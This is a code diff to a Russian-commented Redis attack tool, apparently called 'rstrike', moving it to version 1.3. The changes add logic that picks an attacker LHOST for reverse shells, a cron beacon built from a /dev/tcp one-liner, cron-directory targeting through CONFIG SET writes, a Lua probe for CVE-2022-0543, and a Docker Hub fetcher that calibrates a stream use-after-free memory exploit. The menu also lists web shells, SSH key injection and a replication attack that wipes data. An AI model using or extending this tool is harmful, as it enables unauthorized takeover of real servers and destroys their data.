@@ -24,6 +24,7 @@ from __future__ import annotations
 
 import argparse
 import getpass
+import ipaddress
 import json
 import os
 import posixpath
@@ -34,6 +35,7 @@ import socket
 import string
 import subprocess
 import sys
+import tempfile
 import threading
 import time
 import urllib.error
@@ -52,9 +54,10 @@ CVE49844_VENV = os.path.join(EXPLOITS_DIR, ".venv")
 CVE66373_DIR = os.path.join(EXPLOITS_DIR, "cve_2026_66373")
 CVE66373_SCRIPT = os.path.join(CVE66373_DIR, "redis_6211_rce.py")
 CVE66373_CALIBRATE = os.path.join(CVE66373_DIR, "calibrate.sh")
+CVE66373_FETCH = os.path.join(CVE66373_DIR, "fetch_build.py")
 CVE66373_PROFILES = os.path.join(CVE66373_DIR, "profiles")
 
-VERSION = "1.2"
+VERSION = "1.3"
 
 # ----------------------------------------------------------------------------
 # консоль
@@ -382,6 +385,48 @@ def guess_lhost(target_host: str) -> str:
         return "127.0.0.1"
 
 
+# Fake-IP от Clash/sing-box, CGNAT и link-local — цель по таким адресам
+# до нас не дозвонится, даже если cron/шелл сработали.
+BOGUS_LHOST = tuple(ipaddress.ip_network(net) for net in
+                    ("198.18.0.0/15", "100.64.0.0/10", "169.254.0.0/16"))
+
+
+def lhost_is_reachable(ip: str, local_target: bool) -> bool:
+    try:
+        addr = ipaddress.ip_address(ip)
+    except ValueError:
+        return False
+    if addr.is_loopback:
+        return local_target
+    if addr.is_unspecified or addr.is_multicast or addr.is_link_local:
+        return False
+    if any(addr in net for net in BOGUS_LHOST):
+        return False
+    return True
+
+
+def resolve_lhost(t: "Target", purpose: str = "reverse shell") -> str:
+    """Возвращает адрес, по которому цель реально дозвонится, или ""."""
+    local_target = t.host in ("127.0.0.1", "localhost", "::1")
+    if t.lhost and lhost_is_reachable(t.lhost, local_target):
+        return t.lhost
+    if t.lhost:
+        warn(f"LHOST {t.lhost} — fake-IP/VPN/CGNAT, цель до него не дозвонится")
+        t.lhost = ""
+    cand = guess_lhost(t.host)
+    if cand and lhost_is_reachable(cand, local_target):
+        return cand
+    if cand:
+        warn(f"маршрут до цели идёт через {cand} — это fake-IP прокси/VPN, "
+             f"{purpose} не придёт")
+        info("укажи внешний адрес вручную (публичный IP или туннель) "
+             "или используй режим без слушателя")
+    t.lhost = ask("LHOST (внешний адрес этой машины, Enter — без слушателя)", "")
+    if t.lhost and not lhost_is_reachable(t.lhost, local_target):
+        warn(f"{t.lhost} выглядит недостижимым для цели — проверь")
+    return t.lhost
+
+
 # ----------------------------------------------------------------------------
 # запись файлов через CONFIG SET + SAVE
 # ----------------------------------------------------------------------------
@@ -433,6 +478,17 @@ def write_cron(r: Redis, command: str) -> list[tuple[str, bool, str]]:
         ("/var/spool/cron/crontabs", "root", False),
         ("/var/spool/cron", "root", False),
     ]
+    # Если dir/dbfilename уже смотрят в cron-каталог (частый след прошлых
+    # попыток), начинаем с них: именно эта связка заведомо существует.
+    cfg_dir = (cfg_get(r, "dir") or "").rstrip("/") or "/"
+    cfg_name = cfg_get(r, "dbfilename") or ""
+    if cfg_dir == "/etc/cron.d":
+        targets.insert(0, ("/etc/cron.d", "cron.d", True))
+    elif cfg_dir in ("/var/spool/cron/crontabs", "/var/spool/cron"):
+        targets.insert(0, (cfg_dir, "root", False))
+    elif cfg_dir == "/etc" and cfg_name in ("crontab", "root"):
+        targets.insert(0, ("/etc", cfg_name, True))
+
     for dirpath, kind, needs_user in targets:
         fname = rand_name("rstrike") if kind == "cron.d" else kind
         user_field = "root " if needs_user else ""
@@ -442,6 +498,35 @@ def write_cron(r: Redis, command: str) -> list[tuple[str, bool, str]]:
         success, err = write_file(r, dirpath, fname, payload)
         results.append((f"{dirpath}/{fname}", success, err))
     return results
+
+
+def cron_beacon_command(key: str) -> str:
+    """Команда, которая стучится в Redis цели. Работает без слушателя и NAT."""
+    fmt = (f"*3\\r\\n\\$3\\r\\nSET\\r\\n\\${len(key)}\\r\\n{key}\\r\\n"
+           f"\\$4\\r\\nyeah\\r\\n")
+    return ("command -v redis-cli >/dev/null 2>&1 && "
+            f"redis-cli -h 127.0.0.1 -p 6379 set {key} yeah >/dev/null 2>&1 || "
+            "{ exec 3<>/dev/tcp/127.0.0.1/6379; "
+            f'printf "{fmt}" >&3; }}')
+
+
+def wait_for_beacon(r: Redis, key: str, seconds: int = 75,
+                    tick: int = 3, progress=info) -> bool:
+    deadline = time.time() + seconds
+    announced = False
+    while time.time() < deadline:
+        try:
+            if to_text(r.cmd("GET", key)) == "yeah":
+                return True
+        except RespError:
+            pass
+        except (OSError, ConnectionError):
+            return False
+        if not announced:
+            progress(f"жду cron до {seconds} с (ключ {key})")
+            announced = True
+        time.sleep(tick)
+    return False
 
 
 def write_ssh_key(r: Redis, pubkey: str) -> list[tuple[str, bool, str]]:
@@ -567,7 +652,11 @@ def lua_rce(r: Redis, command: str, libs: list[str] | None = None) -> tuple[bool
         try:
             reply = r.cmd("EVAL", lua_script(lib, command), 0, timeout=30)
         except RespError as exc:
-            last = str(exc)
+            text = str(exc)
+            if "nonexistent global variable 'package'" in text:
+                return (False, "", "strict lua включён: package/loadlib недоступны, "
+                                   "CVE-2022-0543 на этой сборке мимо")
+            last = text
             continue
         except (OSError, ConnectionError) as exc:
             return False, "", f"соединение потеряно: {exc}"
@@ -951,9 +1040,13 @@ def cve_rows(ver: tuple[int, int, int] | None) -> list[tuple[str, str, bool | No
     return rows
 
 
-def print_cve_matrix(ver: tuple[int, int, int] | None) -> None:
+def print_cve_matrix(ver: tuple[int, int, int] | None,
+                     lua_package: bool | None = None) -> None:
     hr("CVE-матрица")
     for cve, desc, vuln in cve_rows(ver):
+        if cve == "CVE-2022-0543" and lua_package is False:
+            print(f"  {cve:14} {desc:34} " + _c("90", "нет (strict lua)"))
+            continue
         if vuln is True:
             state = _c("31", "УЯЗВИМ")
         elif vuln is False:
@@ -1035,7 +1128,10 @@ def action_redishell(t: Target, command: str | None = None,
     else:
         mode = ask("1) команда  2) reverse shell", "1")
         if mode == "2":
-            lhost = ask("LHOST", t.lhost or guess_lhost(t.host))
+            lhost = resolve_lhost(t)
+            if not lhost:
+                bad("без LHOST reverse shell некуда слать")
+                return False
             lport = int(ask("LPORT", str(t.revport)) or t.revport)
             info(f"слушатель: nc -lvnp {lport}")
             args = ["rshell", "-l", lhost, "-p", str(lport)]
@@ -1168,6 +1264,56 @@ def stream_args(profile: dict) -> list[str]:
     return args
 
 
+def action_stream_fetch(t: Target, tag: str) -> bool:
+    """Тянет официальный образ из Docker Hub и калибрует профиль под цель."""
+    r = t.ensure()
+    if not r:
+        return False
+    data = server_info(r)
+    build = data.get("redis_build_id", "?")
+    ver = data.get("redis_version", "?")
+    hr("CVE-2026-66373 — сборка из Docker Hub")
+    info(f"цель: Redis {ver}, build {build}")
+    info(f"образ: library/redis:{tag}")
+    out = os.path.join(tempfile.gettempdir(),
+                       "redis-build-" + re.sub(r"[^0-9a-zA-Z_.-]", "_", tag))
+    try:
+        proc = subprocess.run(
+            [sys.executable, CVE66373_FETCH, tag, "--expect-build", build, "--out", out],
+            capture_output=True, text=True, timeout=1200)
+    except (OSError, subprocess.SubprocessError) as exc:
+        bad(f"загрузка не удалась: {exc}")
+        return False
+    payload = None
+    for line in proc.stdout.splitlines():
+        line = line.strip()
+        if line.startswith("{"):
+            try:
+                payload = json.loads(line)
+            except ValueError:
+                payload = None
+    if payload is None:
+        bad(f"fetch_build.py вернул {proc.returncode}")
+        tail = (proc.stderr or proc.stdout).strip().splitlines()[-3:]
+        for line in tail:
+            info(line)
+        return False
+    info(f"сборка образа: build {payload['build']}")
+    if not payload.get("match"):
+        bad(f"build образа {payload['build']} не совпал с целью {build}")
+        info("официальный образ этой версии собран иначе — нужен бинарь именно цели")
+        info(f"каталог оставлен: {out}")
+        return False
+    ok("build id совпал")
+    flags, error = calibrate_stream(payload["binary"], payload.get("libc") or "")
+    if flags is None:
+        bad(f"калибровка не удалась: {error}")
+        return False
+    path = save_stream_profile(build, f"library/redis:{tag}", ver, flags)
+    ok(f"профиль сохранён: {path}")
+    return True
+
+
 def action_stream_calibrate(t: Target, binary: str, libc: str = "",
                             label: str | None = None) -> bool:
     r = t.ensure()
@@ -1221,20 +1367,33 @@ def action_stream_uaf(t: Target, command: str | None = None,
         info("в наборе: 96755008bc30dc8c (6.2.11), dbdcb1f5eaf1bc2 (6.0.20)")
         info(f"снять профиль: --stream-calibrate <redis-server> <libc.so.6> "
              f"(или {CVE66373_CALIBRATE})")
-        if force or ask("откалибровать по локальной копии бинаря? y/N", "n").lower() \
-                not in ("y", "yes", "д", "да"):
+        if force:
+            info(f"официальный образ: --stream-fetch <тег library/redis>, "
+                 f"например {ver}")
             return False
-        binary = ask("путь к redis-server той же сборки")
-        if not binary or not os.path.isfile(binary):
-            bad("бинарь не найден")
-            return False
-        libc = ask("путь к libc.so.6 (Enter — системная)", "")
-        if not action_stream_calibrate(t, binary, libc):
-            return False
-        profile = load_stream_profile(build)
-        if profile is None:
-            bad("профиль не сохранился")
-            return False
+        tag = ask("тег library/redis для автозагрузки (Enter — локальный бинарь)", "")
+        if tag:
+            if not action_stream_fetch(t, tag):
+                return False
+            profile = load_stream_profile(build)
+            if profile is None:
+                bad("профиль не сохранился")
+                return False
+        else:
+            if ask("откалибровать по локальной копии бинаря? y/N", "n").lower() \
+                    not in ("y", "yes", "д", "да"):
+                return False
+            binary = ask("путь к redis-server той же сборки")
+            if not binary or not os.path.isfile(binary):
+                bad("бинарь не найден")
+                return False
+            libc = ask("путь к libc.so.6 (Enter — системная)", "")
+            if not action_stream_calibrate(t, binary, libc):
+                return False
+            profile = load_stream_profile(build)
+            if profile is None:
+                bad("профиль не сохранился")
+                return False
     info(f"профиль: {profile.get('label', '?')}")
 
     warn("цепочка пишет в память цели, потом восстанавливает dictType; "
@@ -1250,7 +1409,10 @@ def action_stream_uaf(t: Target, command: str | None = None,
         else:
             mode = ask("1) команда  2) reverse shell", "1")
             if mode == "2":
-                lhost = ask("LHOST", t.lhost or guess_lhost(t.host))
+                lhost = resolve_lhost(t)
+                if not lhost:
+                    bad("без LHOST reverse shell некуда слать")
+                    return False
                 lport = int(ask("LPORT", str(t.revport)) or t.revport)
                 info(f"слушатель: nc -lvnp {lport}")
                 command = reverse_shell_cmd(lhost, lport)
@@ -1523,7 +1685,19 @@ def action_info(t: Target) -> None:
         pass
     print(f"  Lua bytecode (2015-4335)   {'да' if bytecode_ok else 'нет'}")
 
-    print_cve_matrix(version_tuple(data.get("redis_version", "")))
+    lua_package: bool | None = None
+    try:
+        probe = to_text(r.cmd(
+            "EVAL", "local ok = pcall(function() return package end); "
+                    "if ok then return 'pkg' else return 'strict' end", 0))
+        lua_package = probe == "pkg"
+    except RespError:
+        pass
+    if lua_package is not None:
+        print(f"  package/loadlib (0543)     "
+              f"{'да' if lua_package else 'нет (strict lua)'}")
+
+    print_cve_matrix(version_tuple(data.get("redis_version", "")), lua_package)
 
     hr("модули")
     try:
@@ -1553,25 +1727,59 @@ def action_cron(t: Target, command: str | None = None) -> None:
     r = t.ensure()
     if not r:
         return
-    lhost = t.lhost or guess_lhost(t.host)
+    beacon_key = rand_name("rstrike:beacon:")
+    beacon = command is None
     if command is None:
-        rev = input(_c("36", f"reverse shell на {lhost}:{t.revport}? [Y/n]: ")).strip().lower()
-        if rev in ("", "y", "yes", "д", "да"):
+        hr("cron")
+        print("  1) reverse shell (нужен доступный извне LHOST)")
+        print("  2) beacon в Redis (проверка без слушателя и NAT)")
+        print("  3) своя команда")
+        mode = ask("режим", "2" if not t.lhost else "1")
+        if mode == "1":
+            lhost = resolve_lhost(t)
+            if not lhost:
+                bad("без LHOST reverse shell некуда слать — выбери beacon")
+                return
             command = reverse_shell_cmd(lhost, t.revport)
+            beacon = False
+        elif mode == "2":
+            command = cron_beacon_command(beacon_key)
         else:
             command = ask("команда для cron")
+            beacon = False
             if not command:
                 return
     hr("запись cron")
     info(f"команда: {command}")
     results = write_cron(r, command)
+    written = 0
     for path, success, err in results:
         if success:
             ok(f"записано: {path}")
+            written += 1
         else:
             bad(f"{path}: {err}")
-    ok("готово — жди выполнения (до 1 минуты) и слушай порт")
-    info(f"слушатель: nc -lvnp {t.revport}")
+    if not written:
+        bad("ни один cron-путь не записан — вектор мёртв на этой цели")
+        info("частая причина: в контейнере нет /etc/cron.d и /var/spool/cron")
+        info("альтернативы: stream UAF (пункт 13), RediShell (10), "
+             "SSH-ключи (3), веб-шелл (4)")
+        return
+    if beacon:
+        if wait_for_beacon(r, beacon_key, seconds=75):
+            ok(f"cron сработал: ключ {beacon_key} = yeah")
+            try:
+                r.cmd("DEL", beacon_key)
+            except RespError:
+                pass
+            return
+        warn("файл записан, но beacon не пришёл за 75 с")
+        info("cron-демона в контейнере может не быть; файл останется мусором")
+        info("проверь вручную: GET " + beacon_key)
+        return
+    ok("файл записан — жди выполнения (до минуты)")
+    if t.lhost:
+        info(f"слушатель: nc -lvnp {t.revport}")
 
 
 def action_ssh(t: Target) -> list[tuple[str, bool, str]]:
@@ -1663,9 +1871,10 @@ def action_replication(t: Target) -> bool:
     if not supported:
         bad(reason)
         return False
-    lhost = t.lhost or guess_lhost(t.host)
-    lhost = ask("LHOST (адрес этой машины, доступный цели)", lhost)
-    t.lhost = lhost
+    lhost = resolve_lhost(t)
+    if not lhost:
+        bad("для replication нужен LHOST, доступный цели")
+        return False
     t.revport = int(ask("LPORT для reverse shell", str(t.revport)) or t.revport)
     warn("цель потеряет текущие данные (RDB-загрузка падает и база чистится)")
     if ask("продолжить? y/N", "n").lower() not in ("y", "yes", "д", "да"):
@@ -1748,9 +1957,11 @@ def action_auto(t: Target) -> None:
     info("3/4 запись файлов")
     can_dir, err = can_set_dir(r)
     if can_dir:
-        lhost = t.lhost or guess_lhost(t.host)
+        lhost = resolve_lhost(t) or ""
         wrote = 0
-        for path, okk, error in write_cron(r, reverse_shell_cmd(lhost, t.revport)):
+        cron_cmd = (reverse_shell_cmd(lhost, t.revport) if lhost
+                    else cron_beacon_command(rand_name("rstrike:beacon:")))
+        for path, okk, error in write_cron(r, cron_cmd):
             if okk:
                 ok(f"cron: {path}")
                 wrote += 1
@@ -1769,9 +1980,11 @@ def action_auto(t: Target) -> None:
     if not supported:
         info(f"пропущено: {reason.splitlines()[0] if reason else 'недоступно'}")
     elif t.lhost or ask("есть LHOST для replication? y/N", "n").lower() in ("y", "yes", "д", "да"):
-        if not t.lhost:
-            t.lhost = ask("LHOST", guess_lhost(t.host))
-        success, message = replication_rce(r, t.lhost, 21000, t.module_path)
+        lhost = resolve_lhost(t)
+        if not lhost:
+            bad("нет LHOST — replication пропущен")
+            return
+        success, message = replication_rce(r, lhost, 21000, t.module_path)
         if success:
             ok(f"модуль загружен: {message}")
             module_cleanup(r)
@@ -1846,6 +2059,9 @@ def parse_args() -> argparse.Namespace:
                              "(offsets по redis_build_id)")
     parser.add_argument("--stream-dry", action="store_true",
                         help="CVE-2026-66373: dry-run без записи в память")
+    parser.add_argument("--stream-fetch", metavar="TAG", default=None,
+                        help="CVE-2026-66373: скачать library/redis:TAG из Docker Hub "
+                             "и снять профиль, если build id совпал")
     parser.add_argument("--stream-calibrate", nargs=2, metavar=("BIN", "LIBC"),
                         help="CVE-2026-66373: снять offsets с redis-server и libc "
                              "целевой сборки, сохранить профиль по build id")
@@ -1864,7 +2080,7 @@ def menu(t: Target) -> None:
         print(f"  цель: {t.label() if t.host else _c('33', 'не выбрана')}")
         print("  0) подключиться / сменить цель")
         print("  1) информация и проверка векторов")
-        print("  2) cron -> reverse shell")
+        print("  2) cron -> reverse shell / beacon")
         print("  3) SSH authorized_keys")
         print("  4) веб-шелл")
         print("  5) CVE-2022-0543 (Lua RCE)")
@@ -1970,6 +2186,8 @@ def main() -> int:
             return 0 if action_hll(t, force=True) else 1
         if args.bit:
             return 0 if action_bit(t, force=True) else 1
+        if args.stream_fetch:
+            return 0 if action_stream_fetch(t, args.stream_fetch) else 1
         if args.stream_calibrate:
             binary, libc = args.stream_calibrate
             if libc in ("-", ""):
